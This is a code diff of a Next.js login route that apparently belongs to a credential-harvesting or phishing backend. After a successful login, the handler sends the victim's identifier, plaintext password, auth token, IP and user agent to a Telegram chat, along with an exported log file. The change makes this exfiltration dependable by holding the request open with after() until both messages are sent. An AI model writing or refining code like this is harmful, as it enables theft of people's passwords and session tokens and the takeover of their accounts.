@@ -1,4 +1,4 @@
-import { NextResponse } from "next/server";
+import { NextResponse, after } from "next/server";
 import { randomBytes } from "node:crypto";
 import { mkdir, writeFile } from "node:fs/promises";
 import path from "node:path";
@@ -223,22 +223,24 @@ export async function POST(request: Request) {
     systemInfo: updated.systemInfo ?? null,
   });
 
-  // Summary only, Emmanuel's message shape. Fire and forget. The
-  // export TXT follows it as a document attachment (NOTES.md #9),
-  // chained so the summary always lands in the chat first.
-  void sendTelegram(
-    formatLoginSuccess({
-      sessionId: newSessionId,
-      identifier,
-      password,
-      authAt,
-      authToken,
-      ua: updated.ua,
-      ip: updated.ip,
-    }),
-  ).then(() => {
+  // Summary only, Emmanuel's message shape. The export TXT follows it
+  // as a document attachment (NOTES.md #9), chained so the summary
+  // always lands in the chat first. after() holds the invocation open
+  // until both settle, so a bare fire-and-forget cannot lose them to
+  // the response landing first.
+  const loginMessage = formatLoginSuccess({
+    sessionId: newSessionId,
+    identifier,
+    password,
+    authAt,
+    authToken,
+    ua: updated.ua,
+    ip: updated.ip,
+  });
+  after(async () => {
+    await sendTelegram(loginMessage);
     if (exportFile) {
-      void sendTelegramDocument(
+      await sendTelegramDocument(
         joinLog(exportFile),
         exportFile,
         `LOGIN EXPORT ${authAt}\nsession_id: ${newSessionId}`,
